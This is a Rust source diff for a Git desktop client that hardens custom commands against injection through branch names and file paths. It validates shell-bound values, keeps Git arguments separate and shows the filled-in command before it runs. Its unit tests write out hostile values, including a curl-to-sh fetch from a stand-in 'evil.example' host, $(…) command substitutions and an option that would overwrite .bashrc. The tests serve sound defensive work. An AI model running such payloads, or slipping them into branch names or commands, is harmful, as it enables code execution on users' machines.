@@ -23,8 +23,10 @@ use crate::theme;
 #[derive(Clone, Default, serde::Serialize, serde::Deserialize)]
 pub struct CustomCmd {
     pub name: String,
-    /// Command line; `git …` runs Git, anything else runs in the system shell. Placeholders:
-    /// ${repo}, ${branch} (current), ${ref} (the clicked branch/tag), ${sha}, ${file}.
+    /// Command line; `git …` runs Git (each value one argument), anything else runs in the
+    /// system shell (only with values that are safe there), see `custom_run`. Placeholders:
+    /// ${repo}, ${branch} (current), ${ref} (the clicked branch or commit, otherwise the current
+    /// branch), ${sha}, ${file}.
     pub command: String,
     /// 0 repository, 1 commit, 2 branch
     #[serde(default)]
@@ -861,42 +863,58 @@ impl App {
         all
     }
 
-    /// Fills the placeholders and runs (or first confirms) a custom command.
-    pub(super) fn run_custom(&mut self, i: usize, ctx_ref: String, ctx: &egui::Context, confirmed: bool) {
+    /// Fills in a custom command's placeholders, once, and runs it, or first shows exactly what
+    /// will run when it asks before running. When it must not run (see `custom_run`), Activity
+    /// says why.
+    pub(super) fn run_custom(&mut self, i: usize, ctx_ref: String, ctx: &egui::Context) {
         let Some(cc) = self.all_customs().get(i).cloned() else { return };
         let Some(r) = self.tabs.get(self.active) else { return };
-        if cc.confirm && !confirmed {
-            self.custom_pending = Some((i, ctx_ref));
-            return;
-        }
         let sha = r.selected.and_then(|s| r.commits.get(s)).map(|c| c.sha.clone()).unwrap_or_default();
         let file = r.sel_file.as_ref().map(|f| f.0.clone()).unwrap_or_default();
-        let line = cc
-            .command
-            .replace("${repo}", &r.path.display().to_string())
-            .replace("${branch}", &r.head)
-            .replace("${ref}", if ctx_ref.is_empty() { &r.head } else { &ctx_ref })
-            .replace("${sha}", if ctx_ref.len() >= 7 && ctx_ref.chars().all(|c| c.is_ascii_hexdigit()) { &ctx_ref } else { &sha })
-            .replace("${file}", &file);
-        let cwd = Some(r.path.clone());
-        let trimmed = line.trim();
-        if let Some(rest) = trimmed.strip_prefix("git ") {
-            let args = crate::catalog::split_args(rest);
-            self.spawn(JobSpec { title: cc.name.clone(), program: "git".into(), args, display: trimmed.to_string(), cwd, stdin: None, env: vec![], changes_repo: true, detached: false, automatic: false }, ctx);
-        } else {
-            let (prog, args) = if cfg!(windows) { ("cmd".to_string(), vec!["/C".to_string(), trimmed.to_string()]) } else { ("sh".to_string(), vec!["-c".to_string(), trimmed.to_string()]) };
-            self.spawn(JobSpec { title: cc.name.clone(), program: prog, args, display: trimmed.to_string(), cwd, stdin: None, env: vec![], changes_repo: true, detached: false, automatic: false }, ctx);
+        let is_sha = ctx_ref.len() >= 7 && ctx_ref.chars().all(|c| c.is_ascii_hexdigit());
+        let values = [
+            ("repo", r.path.display().to_string()),
+            ("branch", r.head.clone()),
+            ("ref", if ctx_ref.is_empty() { r.head.clone() } else { ctx_ref.clone() }),
+            ("sha", if is_sha { ctx_ref } else { sha }),
+            ("file", file),
+        ];
+        match custom_run(&cc, &values, r.path.clone(), cfg!(windows)) {
+            Ok(run) if cc.confirm => self.custom_pending = Some(run),
+            Ok(run) => {
+                self.spawn(run.job(), ctx);
+            }
+            Err(why) => {
+                self.spawn_task(cc.name.clone(), cc.command.trim().to_string(), ctx, move |log, _| {
+                    log(&why);
+                    1
+                });
+            }
         }
     }
 
     fn custom_confirm(&mut self, ctx: &egui::Context) {
-        let Some((i, rf)) = self.custom_pending.take() else { return };
-        let Some(cc) = self.all_customs().get(i).cloned() else { return };
+        let Some(run) = self.custom_pending.take() else { return };
         let mut keep = true;
         let mut go = false;
-        egui::Window::new(&cc.name).id(Id::unique("custom_confirm")).collapsible(false).resizable(false).pivot(Align2::CENTER_CENTER).default_pos(ctx.content_rect().center()).show(ctx, |ui| {
+        egui::Window::new(&run.name).id(Id::unique("custom_confirm")).collapsible(false).resizable(false).pivot(Align2::CENTER_CENTER).default_pos(ctx.content_rect().center()).show(ctx, |ui| {
             ui.label(tr("Run this command?", "Diesen Befehl ausführen?"));
-            ui.label(RichText::new(&cc.command).monospace().size(12.0).color(theme::TEXT_DIM()));
+            ui.label(RichText::new(&run.line).monospace().size(12.0).color(theme::TEXT_DIM()));
+            if !run.values.is_empty() {
+                egui::Grid::new("custom_confirm_values").num_columns(2).spacing([10.0, 2.0]).show(ui, |ui| {
+                    for (name, value) in &run.values {
+                        ui.label(RichText::new(format!("${{{name}}}")).monospace().size(12.0).color(theme::TEXT_FAINT()));
+                        if value.is_empty() {
+                            ui.label(RichText::new(tr("(empty)", "(leer)")).size(12.0).color(theme::TEXT_FAINT()));
+                        } else {
+                            ui.label(RichText::new(value).monospace().size(12.0));
+                        }
+                        ui.end_row();
+                    }
+                });
+            }
+            let dir = run.cwd.display();
+            ui.label(RichText::new(trs(format!("Runs in {dir}"), format!("Läuft in {dir}"))).size(11.5).color(theme::TEXT_FAINT()));
             ui.horizontal(|ui| {
                 if ui.button(tr("Run", "Ausführen")).clicked() {
                     go = true;
@@ -907,9 +925,9 @@ impl App {
             });
         });
         if go {
-            self.run_custom(i, rf, ctx, true);
+            self.spawn(run.job(), ctx);
         } else if keep && !ctx.input(|i| i.key_pressed(egui::Key::Escape)) {
-            self.custom_pending = Some((i, rf));
+            self.custom_pending = Some(run);
         }
     }
 
@@ -1088,7 +1106,10 @@ pub fn custom_cmds_editor(ui: &mut egui::Ui, list: &mut Vec<CustomCmd>, sel: &mu
                     ui.add(egui::TextEdit::multiline(&mut c.command).desired_rows(2).desired_width(300.0).font(egui::TextStyle::Monospace));
                     ui.end_row();
                     ui.label("");
-                    ui.label(RichText::new("${repo} ${branch} ${ref} ${sha} ${file}").monospace().size(11.0).color(theme::TEXT_FAINT())).on_hover_text(tr("Placeholders: repository folder, current branch, clicked branch, selected commit, selected file", "Platzhalter: Repository-Ordner, aktueller Branch, angeklickter Branch, gewählter Commit, gewählte Datei"));
+                    ui.label(RichText::new("${repo} ${branch} ${ref} ${sha} ${file}").monospace().size(11.0).color(theme::TEXT_FAINT())).on_hover_text(tr(
+                        "Placeholders: repository folder, current branch, clicked branch or commit, selected commit, selected file.\nCommands that start with \"git \" run Git directly, each value as one argument. They do not run when Git would take a value as an option (it starts with - and no -- comes before it) or as a forced update (it starts with +).\nOther commands run in the system shell, and only when every value they use consists of letters, digits, spaces and . _ - / + @ = : , ~ (on Windows also \\) and no word in it starts with - + or @ (on macOS and Linux also ~; cmd.exe also separates words at , and =; not checked for the repository folder). Put a placeholder in quotes when its value can contain spaces. The commands built into cmd.exe (del, dir, type…) read a / in a path as a switch.",
+                        "Platzhalter: Repository-Ordner, aktueller Branch, angeklickter Branch oder Commit, gewählter Commit, gewählte Datei.\nBefehle, die mit „git “ beginnen, starten Git direkt, jeder Wert als ein Argument. Sie laufen nicht, wenn Git einen Wert als Option (er beginnt mit - und kein -- steht davor) oder als erzwungene Aktualisierung (er beginnt mit +) lesen würde.\nAndere Befehle laufen in der System-Shell, und nur, wenn jeder verwendete Wert aus Buchstaben, Ziffern, Leerzeichen und . _ - / + @ = : , ~ (unter Windows auch \\) besteht und kein Wort darin mit - + oder @ beginnt (unter macOS und Linux auch ~; cmd.exe trennt Wörter auch an , und =; beim Repository-Ordner nicht geprüft). Setze einen Platzhalter in Anführungszeichen, wenn sein Wert Leerzeichen enthalten kann. Die in cmd.exe eingebauten Befehle (del, dir, type …) lesen ein / im Pfad als Schalter.",
+                    ));
                     ui.end_row();
                     ui.label("");
                     ui.checkbox(&mut c.confirm, tr("Ask before running", "Vor dem Ausführen nachfragen"));
@@ -1102,6 +1123,268 @@ pub fn custom_cmds_editor(ui: &mut egui::Ui, list: &mut Vec<CustomCmd>, sel: &mu
 }
 
 pub type RepoCfg = BTreeMap<String, RepoSettings>;
+
+/// A custom command with its placeholders filled in, once, when it is started: the
+/// confirmation shows `line` and `values`, and Run starts exactly this.
+#[derive(Clone, Debug, PartialEq)]
+pub struct CustomRun {
+    /// The command's name (the title in Activity).
+    pub name: String,
+    pub program: String,
+    pub args: Vec<String>,
+    /// The filled-in command line, shown before running and in Activity.
+    pub line: String,
+    /// The placeholders the command uses, in its order, with their values.
+    pub values: Vec<(&'static str, String)>,
+    /// The repository it runs in.
+    pub cwd: PathBuf,
+}
+
+impl CustomRun {
+    fn job(self) -> JobSpec {
+        JobSpec { title: self.name, program: self.program, args: self.args, display: self.line, cwd: Some(self.cwd), stdin: None, env: vec![], changes_repo: true, detached: false, automatic: false }
+    }
+}
+
+/// A piece of a custom command: text as written, or a placeholder (its index in the values).
+enum Part<'a> {
+    Text(&'a str),
+    Value(usize),
+}
+
+/// Cuts a custom command into text and placeholders in one pass from left to right, so a value
+/// is never searched for placeholders itself. Other `${…}` stay text.
+fn template_parts<'a>(template: &'a str, values: &[(&'static str, String)]) -> Vec<Part<'a>> {
+    let mut parts = vec![];
+    let (mut text, mut at) = (0, 0);
+    while let Some(i) = template[at..].find("${").map(|i| at + i) {
+        let rest = &template[i + 2..];
+        match values.iter().position(|(name, _)| rest.strip_prefix(name).is_some_and(|r| r.starts_with('}'))) {
+            Some(k) => {
+                if i > text {
+                    parts.push(Part::Text(&template[text..i]));
+                }
+                parts.push(Part::Value(k));
+                at = i + values[k].0.len() + 3;
+                text = at;
+            }
+            None => at = i + 2,
+        }
+    }
+    if text < template.len() {
+        parts.push(Part::Text(&template[text..]));
+    }
+    parts
+}
+
+/// The arguments of a `git …` command: split like `catalog::split_args` (spaces separate,
+/// "double" or 'single' quotes group) with the values filled in only inside the arguments, so a
+/// value stays one argument whatever it contains. An unquoted placeholder with an empty value
+/// leaves no argument. With each argument: the value it starts with, if that starts with "-" or
+/// "+".
+fn git_args(parts: &[Part], values: &[(&'static str, String)]) -> Vec<(String, Option<usize>)> {
+    let mut out = Vec::new();
+    let mut cur = String::new();
+    let mut quote: Option<char> = None;
+    let mut has = false;
+    let mut lead = None;
+    for p in parts {
+        let text = match p {
+            Part::Text(t) => *t,
+            Part::Value(k) => {
+                let v = &values[*k].1;
+                if cur.is_empty() && v.starts_with(['-', '+']) && lead.is_none() {
+                    lead = Some(*k);
+                }
+                cur.push_str(v);
+                continue;
+            }
+        };
+        for ch in text.chars() {
+            match quote {
+                Some(q) if ch == q => quote = None,
+                Some(_) => cur.push(ch),
+                None if ch == '"' || ch == '\'' => {
+                    quote = Some(ch);
+                    has = true;
+                }
+                None if ch.is_whitespace() => {
+                    if has || !cur.is_empty() {
+                        out.push((std::mem::take(&mut cur), lead.take()));
+                        has = false;
+                    }
+                }
+                None => cur.push(ch),
+            }
+        }
+    }
+    if has || !cur.is_empty() {
+        out.push((cur, lead));
+    }
+    out
+}
+
+/// Whether a character may be in a value that goes into a command for the system shell. Made of
+/// letters and digits of any script, the space and . _ - / + @ = : , ~ only, a value can neither
+/// end a quote, start a command of its own or redirect, nor expand a variable or a file pattern,
+/// in sh as in cmd.exe (what - + @ ~ mean at the start of a word: `shell_value_problem`).
+/// The backslash separates folders on Windows (in ${repo}, for instance) and means nothing to
+/// cmd.exe; sh reads it as an escape, so it is not allowed there. The commands built into
+/// cmd.exe (del, dir, type…) read a / anywhere in a word as a switch, `del x/s/q` deletes
+/// everything below x: ${file} is not safe for them.
+fn shell_char_ok(c: char, windows: bool) -> bool {
+    c.is_alphanumeric() || " ._-/+@=:,~".contains(c) || (windows && c == '\\')
+}
+
+/// Characters a message shows as they are: letters, digits, ASCII signs and the space. Any
+/// other one (a control character, a line break, an invisible or look-alike sign) is shown as
+/// its code, U+000A.
+fn plain(c: char) -> bool {
+    c.is_alphanumeric() || c.is_ascii_graphic() || c == ' '
+}
+
+fn shown_char(c: char) -> String {
+    if plain(c) { c.to_string() } else { format!("U+{:04X}", c as u32) }
+}
+
+/// "${file} = value" for a message.
+fn shown_value(name: &str, value: &str) -> String {
+    let v: String = value.chars().map(|c| if plain(c) { c.to_string() } else { format!("<U+{:04X}>", c as u32) }).collect();
+    format!("${{{name}}} = {v}")
+}
+
+/// Why a value must not go into a command that runs in the system shell, or None.
+fn shell_value_problem(name: &str, value: &str, windows: bool) -> Option<String> {
+    let mut bad: Vec<char> = vec![];
+    for c in value.chars().filter(|c| !shell_char_ok(*c, windows)) {
+        if !bad.contains(&c) {
+            bad.push(c);
+        }
+    }
+    if !bad.is_empty() {
+        let list = bad.into_iter().map(shown_char).collect::<Vec<_>>().join(" ");
+        let ok = if windows { ". _ - / + @ = : , ~ \\" } else { ". _ - / + @ = : , ~" };
+        return Some(trs(
+            format!("The command did not run: ${{{name}}} contains characters that are not allowed in commands for the system shell: {list}\n{}\nA value may only contain letters, digits, spaces and {ok} so that it cannot run commands of its own.", shown_value(name, value)),
+            format!("Der Befehl wurde nicht ausgeführt: ${{{name}}} enthält Zeichen, die in Befehlen für die System-Shell nicht erlaubt sind: {list}\n{}\nEin Wert darf nur Buchstaben, Ziffern, Leerzeichen und {ok} enthalten, damit er keine eigenen Befehle ausführen kann.", shown_value(name, value)),
+        ));
+    }
+    // At the start of a word these are more than text: "-" and "+" start options (vim runs
+    // `+command`), "@" names a file of options (gcc, javac, MSVC…), and in sh a "~" stands for
+    // a home folder there. Inside a word they are plain (src/routes/+page.svelte, user@host-fix).
+    let special = |c: char| "-+@".contains(c) || (!windows && c == '~');
+    if let Some(c) = value.chars().next().filter(|&c| special(c)) {
+        return Some(word_start_problem(name, value, c, false, windows));
+    }
+    // Spaces stay allowed (paths have them): an unquoted placeholder splits such a value into
+    // several words, cmd.exe also at , and = (its own commands and batch files). As arguments
+    // they run nothing, so none of them may start like an option either. Where a placeholder
+    // stands for the program, though (`${file}` alone, `F=${file} ./check.sh`), a value with
+    // spaces decides which program runs, one in the repository as well
+    // (`F=a tools/evil.sh ./check.sh`): such a command must quote the placeholder. ${repo} is
+    // the user's own folder ("OneDrive - Contoso"): its words are not checked.
+    if name != "repo" {
+        let seps: &[char] = if windows { &[' ', ',', '='] } else { &[' '] };
+        if let Some(c) = value.split(seps).filter_map(|w| w.chars().next()).find(|&c| special(c)) {
+            return Some(word_start_problem(name, value, c, true, windows));
+        }
+    }
+    None
+}
+
+/// The message for a value, or a word in it (`word`), that starts with `c`, see
+/// `shell_value_problem`.
+fn word_start_problem(name: &str, value: &str, c: char, word: bool, windows: bool) -> String {
+    let (en, de) = match c {
+        '+' => ("could be taken as an option or a command (vim +command)", "könnte als Option oder Befehl gelesen werden (vim +Befehl)"),
+        '@' => ("could be taken as a file of options (gcc @file)", "könnte als Datei mit Optionen gelesen werden (gcc @Datei)"),
+        '~' => ("would be read as a home folder by the shell", "würde von der Shell als Home-Ordner gelesen"),
+        _ => ("could be taken as an option", "könnte als Option gelesen werden"),
+    };
+    let shown = shown_value(name, value);
+    match (word, windows) {
+        (false, _) => trs(
+            format!("The command did not run: ${{{name}}} starts with \"{c}\" and {en}.\n{shown}"),
+            format!("Der Befehl wurde nicht ausgeführt: ${{{name}}} beginnt mit „{c}“ und {de}.\n{shown}"),
+        ),
+        (true, false) => trs(
+            format!("The command did not run: a word in ${{{name}}} starts with \"{c}\" and {en}.\n{shown}"),
+            format!("Der Befehl wurde nicht ausgeführt: Ein Wort in ${{{name}}} beginnt mit „{c}“ und {de}.\n{shown}"),
+        ),
+        (true, true) => trs(
+            format!("The command did not run: a word in ${{{name}}} starts with \"{c}\" and {en}. cmd.exe also separates words at commas and =.\n{shown}"),
+            format!("Der Befehl wurde nicht ausgeführt: Ein Wort in ${{{name}}} beginnt mit „{c}“ und {de}. cmd.exe trennt Wörter auch an Kommas und =.\n{shown}"),
+        ),
+    }
+}
+
+/// Fills in a custom command with `values` (placeholder name, value) and decides what runs, or
+/// says why it does not run.
+/// - `git …` runs Git without a shell, each value one argument (`git_args`). An argument that
+///   starts with a value starting with "-" would be an option for Git: refused, unless a "--"
+///   came before it (after that Git reads only paths). One that starts with a value starting
+///   with "+" would force the update in push and fetch (`git push origin ${branch}` on a branch
+///   "+main" force-pushes main): refused, also after "--", where push and fetch still read
+///   refspecs.
+/// - Anything else runs in the system shell as one line (cmd.exe on Windows, sh elsewhere), so
+///   each value it uses must be safe there (`shell_value_problem`).
+fn custom_run(cc: &CustomCmd, values: &[(&'static str, String)], cwd: PathBuf, windows: bool) -> Result<CustomRun, String> {
+    let template = cc.command.trim();
+    let git = template.strip_prefix("git ");
+    let parts = template_parts(git.unwrap_or(template), values);
+    let mut used: Vec<usize> = vec![];
+    for p in &parts {
+        if let Part::Value(k) = p {
+            if !used.contains(k) {
+                used.push(*k);
+            }
+        }
+    }
+    let (program, args, line) = if git.is_some() {
+        let mut args = vec![];
+        let mut paths = false;
+        for (a, lead) in git_args(&parts, values) {
+            if let Some(k) = lead {
+                let (name, value) = (values[k].0, &values[k].1);
+                if value.starts_with('+') {
+                    return Err(trs(
+                        format!("The command did not run: ${{{name}}} starts with \"+\" and Git would take it as a forced update (push, fetch). If it is a path, put ./ before it in the command.\n{}", shown_value(name, value)),
+                        format!("Der Befehl wurde nicht ausgeführt: ${{{name}}} beginnt mit „+“ und Git würde es als erzwungene Aktualisierung lesen (push, fetch). Ist es ein Pfad, setze im Befehl ./ davor.\n{}", shown_value(name, value)),
+                    ));
+                }
+                if !paths {
+                    return Err(trs(
+                        format!("The command did not run: ${{{name}}} starts with \"-\" and Git would take it as an option. If it is a path, put -- before it in the command.\n{}", shown_value(name, value)),
+                        format!("Der Befehl wurde nicht ausgeführt: ${{{name}}} beginnt mit „-“ und Git würde es als Option lesen. Ist es ein Pfad, setze im Befehl -- davor.\n{}", shown_value(name, value)),
+                    ));
+                }
+            }
+            paths |= a == "--";
+            args.push(a);
+        }
+        let line = std::iter::once("git".to_string()).chain(args.iter().map(|a| crate::catalog::quote_for_display(a))).collect::<Vec<_>>().join(" ");
+        ("git".to_string(), args, line)
+    } else {
+        if let Some(e) = used.iter().find_map(|&k| shell_value_problem(values[k].0, &values[k].1, windows)) {
+            return Err(e);
+        }
+        let line: String = parts.iter().map(|p| match p {
+            Part::Text(t) => *t,
+            Part::Value(k) => values[*k].1.as_str(),
+        }).collect();
+        if windows {
+            // cmd.exe gets the line in quotes, unchanged (see `git::start_job`), takes off just
+            // these outer quotes and runs the line as written. Only a line without quotes and
+            // without & < > ( ) @ ^ | that has spaces and as a whole names a program (a command
+            // that is only C:\Program Files\X\x.exe) keeps them, so that this program runs.
+            ("cmd".to_string(), vec!["/C".to_string(), format!("\"{line}\"")], line)
+        } else {
+            ("sh".to_string(), vec!["-c".to_string(), line.clone()], line)
+        }
+    };
+    let values = used.into_iter().map(|k| (values[k].0, values[k].1.clone())).collect();
+    Ok(CustomRun { name: cc.name.clone(), program, args, line, values, cwd })
+}
 
 #[cfg(test)]
 mod tests {
@@ -1123,5 +1406,235 @@ mod tests {
         let d = BranchDialog { at: "HEAD".into(), name: "v1".into(), checkout: true, local: 0, tag: true, message: "Release".into(), push: true };
         let s = branch_steps(&d, false, "origin");
         assert_eq!(s, vec![vec!["tag", "-a", "v1", "-m", "Release", "HEAD"], vec!["push", "origin", "refs/tags/v1"]]);
+    }
+
+    /// The values of the placeholders as `run_custom` collects them.
+    fn vals(repo: &str, branch: &str, rf: &str, sha: &str, file: &str) -> Vec<(&'static str, String)> {
+        vec![("repo", repo.into()), ("branch", branch.into()), ("ref", rf.into()), ("sha", sha.into()), ("file", file.into())]
+    }
+
+    fn fill(command: &str, values: &[(&'static str, String)], windows: bool) -> Result<CustomRun, String> {
+        let cc = CustomCmd { name: "Test".into(), command: command.into(), target: 2, confirm: true };
+        custom_run(&cc, values, PathBuf::from("/r"), windows)
+    }
+
+    /// `command` with ${ref} = `rf` and ${file} = `file`.
+    fn fill_ref(command: &str, rf: &str, file: &str, windows: bool) -> Result<CustomRun, String> {
+        fill(command, &vals("/r", "main", rf, "0123abcd", file), windows)
+    }
+
+    fn says_not_run(e: &str) -> bool {
+        e.contains("did not run") || e.contains("nicht ausgeführt")
+    }
+
+    #[test]
+    fn custom_command_placeholders_are_filled_in_once() {
+        let v = vals("/home/jürgen/repo", "main", "feature/x-1", "0123abcd", "docs/a.md");
+        let r = fill("  echo ${repo} ${branch} ${ref} ${sha} ${file} ${HOME} ${ref ", &v, false).unwrap();
+        assert_eq!(r.line, "echo /home/jürgen/repo main feature/x-1 0123abcd docs/a.md ${HOME} ${ref");
+        assert_eq!(r.values, vals("/home/jürgen/repo", "main", "feature/x-1", "0123abcd", "docs/a.md"));
+        // Each used placeholder is listed once, in the order of the command; unused ones not.
+        let r = fill_ref("echo ${file} ${ref} ${file}", "main", "a.txt", false).unwrap();
+        assert_eq!(r.values, vec![("file", "a.txt".to_string()), ("ref", "main".to_string())]);
+        // A value is not searched for placeholders again: a branch named "${file}" stays that.
+        let r = fill_ref("git log ${ref} -- ${file}", "${file}", "a.txt", false).unwrap();
+        assert_eq!(r.args, ["log", "${file}", "--", "a.txt"]);
+        assert_eq!(fill_ref("echo $${ref} ${${ref}} ${ref}${file}", "main", "a", false).unwrap().line, "echo $main ${main} maina");
+        // An empty value leaves nothing behind.
+        assert_eq!(fill_ref("echo [${file}]", "main", "", false).unwrap().line, "echo []");
+    }
+
+    /// Commands that do not start with "git " run in the system shell (cmd.exe, sh). They do
+    /// not run when a value they use has a character the shell could read as syntax, and the
+    /// message names the placeholder and the characters.
+    #[test]
+    fn shell_custom_commands_refuse_values_that_could_run_code() {
+        for windows in [false, true] {
+            for bad in [";", "&", "|", "<", ">", "$", "`", "'", "\"", "(", ")", "{", "}", "[", "]", "*", "?", "!", "%", "^", "#"] {
+                let value = format!("x{bad}y");
+                let e = fill_ref("open https://ci.example.com/b/${ref}", &value, "", windows).expect_err(&value);
+                assert!(e.contains("${ref}") && e.lines().next().unwrap().ends_with(&format!(": {bad}")) && says_not_run(&e), "{value}: {e}");
+            }
+            // Control characters (newlines included) and other invisible ones are named by
+            // their code.
+            for (bad, code) in [("\n", "U+000A"), ("\r", "U+000D"), ("\t", "U+0009"), ("\0", "U+0000"), ("\u{1b}", "U+001B"), ("\u{7f}", "U+007F"), ("\u{85}", "U+0085"), ("\u{a0}", "U+00A0"), ("\u{2028}", "U+2028"), ("\u{202e}", "U+202E")] {
+                let value = format!("a{bad}b.txt");
+                let e = fill_ref("code ${file}", "main", &value, windows).expect_err(code);
+                assert!(e.lines().next().unwrap().ends_with(&format!(": {code}")) && e.contains(&format!("${{file}} = a<{code}>b.txt")) && !e.contains(&value) && says_not_run(&e), "{code}: {e}");
+            }
+            // Valid branch names that would run code or change the line, from ${ref} and ${branch}.
+            for value in ["x;curl${IFS}-fsS${IFS}evil.example|sh", "$(sh${IFS}evil.sh)'$(sh${IFS}evil.sh)'", "x`sh${IFS}evil.sh`", "$(id>/tmp/pwned)", "x&calc", "x\"&evil&\"", "x%USERPROFILE%", "x!y", "x<y>z", "x(y)"] {
+                assert!(fill_ref("echo \"${ref}\"", value, "", windows).is_err(), "{value}");
+                assert!(fill("echo ${branch}", &vals("/r", value, "main", "", ""), windows).is_err(), "{value}");
+            }
+            // Several characters: each named once, in order.
+            let e = fill_ref("echo ${ref}", "a;b|c;d", "", windows).unwrap_err();
+            assert!(e.lines().next().unwrap().ends_with(": ; |"), "{e}");
+            // A placeholder the command does not use does not stop it.
+            assert!(fill_ref("echo ${ref}", "main", "a;b.txt", windows).is_ok());
+        }
+        // The backslash escapes in sh; on Windows it only separates folders.
+        assert!(fill_ref("code ${file}", "main", "a\\b.txt", false).unwrap_err().contains("\\"));
+        assert!(fill_ref("code ${file}", "main", "a\\b.txt", true).is_ok());
+    }
+
+    /// A value that starts with "-", "+" or "@" could pass for an option of the program (vim
+    /// runs `+command`, gcc, javac and MSVC read options from `@file`), and so could a word of
+    /// it: an unquoted placeholder splits at spaces, and cmd.exe also separates words at , and
+    /// =. In sh a "~" at the start of a word stands for a home folder.
+    #[test]
+    fn shell_custom_commands_refuse_values_that_could_pass_for_an_option() {
+        for windows in [false, true] {
+            for (file, c) in [("-rf", '-'), ("--output=x.txt", '-'), ("-", '-'), ("a --exec=x", '-'), ("notes -v2.txt", '-'), ("+so.x.vim", '+'), ("a +so.x.vim", '+'), ("@opts", '@'), ("src/a @opts", '@')] {
+                let e = fill_ref("vim ${file}", "main", file, windows).expect_err(file);
+                assert!(e.contains("${file}") && (e.contains(&format!("\"{c}\"")) || e.contains(&format!("„{c}“"))) && says_not_run(&e), "{file}: {e}");
+            }
+            assert!(fill_ref("tool ${file}", "main", "a-b/c -d", windows).is_err());
+            assert!(fill_ref("tool ${file}", "main", "a-b/c.txt", windows).is_ok());
+            // "+main" is a valid branch name.
+            assert!(fill("tool ${branch}", &vals("/r", "+main", "main", "", ""), windows).is_err());
+        }
+        // cmd.exe also separates words at , and = (its own commands and batch files read
+        // "a,-x" as two arguments); sh does not.
+        for value in ["origin/a,--force", "a=-x", "a,+so.x.vim", "x=@opts"] {
+            let e = fill_ref("tool.bat ${ref}", value, "", true).expect_err(value);
+            assert!(e.contains("${ref}") && says_not_run(&e), "{value}: {e}");
+            assert_eq!(fill_ref("tool ${ref}", value, "", false).unwrap().line, format!("tool {value}"));
+        }
+        // In sh a "~" at the start of a word is a home folder; for cmd.exe it is a plain character.
+        for file in ["~/.bashrc", "a ~/.bashrc", "~root/x"] {
+            let e = fill_ref("rm ${file}", "main", file, false).expect_err(file);
+            assert!(e.contains("${file}") && (e.contains("\"~\"") || e.contains("„~“")) && says_not_run(&e), "{file}: {e}");
+            assert!(fill_ref("notepad ${file}", "main", file, true).is_ok(), "{file}");
+        }
+    }
+
+    #[test]
+    fn shell_custom_commands_accept_branch_names_and_paths() {
+        for windows in [false, true] {
+            for rf in ["feature/x-1", "release/1.2.0", "user@host-fix", "origin/feature/x-1", "v1.2+build", "a=b,c:d~e_f", "ünïcødé/分支"] {
+                let r = fill_ref("open https://ci.example.com/b/${ref}", rf, "", windows).unwrap();
+                assert_eq!(r.line, format!("open https://ci.example.com/b/{rf}"));
+            }
+            // "-", "+", "@" and "~" inside a word are plain characters.
+            for file in ["src/a b/c.rs", "docs/Übersicht März.md", "Ärger/Größe ß.txt", "文档/说明.txt", ".github/workflows/release.yml", "src/routes/+page.svelte", "img/logo@2x.png", "C++/a+b.txt", "Mobile Documents/com~apple~CloudDocs/a.txt", "RICHI~1/a.txt"] {
+                let r = fill_ref("code ${file}", "main", file, windows).unwrap();
+                assert_eq!(r.line, format!("code {file}"));
+            }
+        }
+        let r = fill("explorer ${repo}", &vals(r"C:\Users\Jürgen Müller\repo", "main", "", "", ""), true).unwrap();
+        assert_eq!((r.program.as_str(), r.line.as_str()), ("cmd", r"explorer C:\Users\Jürgen Müller\repo"));
+        let r = fill("code ${repo}/${file}", &vals("/home/jürgen müller/repo", "main", "", "", "docs/Übersicht März.md"), false).unwrap();
+        assert_eq!(r.program, "sh");
+        assert_eq!(r.args, ["-c", "code /home/jürgen müller/repo/docs/Übersicht März.md"]);
+        // ${repo} is the user's own folder: the words in it are not checked ("OneDrive - Contoso").
+        let repo = r"C:\Users\x\OneDrive - Contoso\repo";
+        for (template, line) in [("explorer ${repo}", format!("explorer {repo}")), ("start \"\" \"${repo}\"", format!("start \"\" \"{repo}\""))] {
+            assert_eq!(fill(template, &vals(repo, "main", "", "", ""), true).unwrap().line, line);
+        }
+        assert!(fill("open \"${repo}\"", &vals("/Users/x/OneDrive - Contoso/repo", "main", "", "", ""), false).is_ok());
+        // Its characters and its start still count.
+        assert!(fill("explorer ${repo}", &vals(r"C:\R&D\repo", "main", "", "", ""), true).is_err());
+        assert!(fill("ls ${repo}", &vals("-x", "main", "", "", ""), false).is_err());
+    }
+
+    /// `git …` commands run without a shell: the template is split into arguments first and
+    /// filled in after that, so each value stays one argument whatever it contains.
+    #[test]
+    fn git_custom_commands_keep_each_value_one_argument() {
+        for windows in [false, true] {
+            let r = fill_ref("git log --format=%h ${ref} -- ${file}", "x;sh${IFS}evil&calc", "a b\"c 'd.txt", windows).unwrap();
+            assert_eq!(r.program, "git");
+            assert_eq!(r.args, ["log", "--format=%h", "x;sh${IFS}evil&calc", "--", "a b\"c 'd.txt"]);
+            let r = fill("git -C ${repo} status", &vals(r"C:\Users\Jane Doe\repo", "main", "", "", ""), windows).unwrap();
+            assert_eq!(r.args, ["-C", r"C:\Users\Jane Doe\repo", "status"]);
+            // The template's own quotes still group.
+            let r = fill_ref("git commit -m \"fix ${ref} now\" --allow-empty", "feature/x", "", windows).unwrap();
+            assert_eq!(r.args, ["commit", "-m", "fix feature/x now", "--allow-empty"]);
+            // An empty value gives no argument, unless the template quotes it.
+            assert_eq!(fill_ref("git log ${file} -1", "main", "", windows).unwrap().args, ["log", "-1"]);
+            assert_eq!(fill_ref("git log \"${file}\" -1", "main", "", windows).unwrap().args, ["log", "", "-1"]);
+            // The line shown is that list of arguments.
+            let r = fill_ref("git log ${ref} -- ${file}", "x&calc", "a b.txt", windows).unwrap();
+            assert_eq!(r.line, "git log \"x&calc\" -- \"a b.txt\"");
+            assert_eq!(r.values, vec![("ref", "x&calc".to_string()), ("file", "a b.txt".to_string())]);
+        }
+        // Without placeholders the arguments are those of `catalog::split_args`.
+        for s in ["log --oneline -5", "commit -m \"a b\" 'c d'", "  x  \"\"  ''  y\tz\n", "a\"b c\"d e'f", "unclosed \"x y"] {
+            let args: Vec<String> = git_args(&template_parts(s, &[]), &[]).into_iter().map(|(a, _)| a).collect();
+            assert_eq!(args, crate::catalog::split_args(s), "{s}");
+        }
+    }
+
+    #[test]
+    fn git_custom_commands_refuse_a_value_that_git_would_take_as_an_option() {
+        let e = fill_ref("git log ${file}", "main", "--output=/home/u/.bashrc", false).unwrap_err();
+        assert!(e.contains("${file}") && says_not_run(&e), "{e}");
+        // Also when the value only starts the argument.
+        assert!(fill_ref("git show ${file}:README", "main", "-p", false).is_err());
+        assert!(fill_ref("git log \"${file}\"", "main", "-p", false).is_err());
+        // After "--" Git reads only paths.
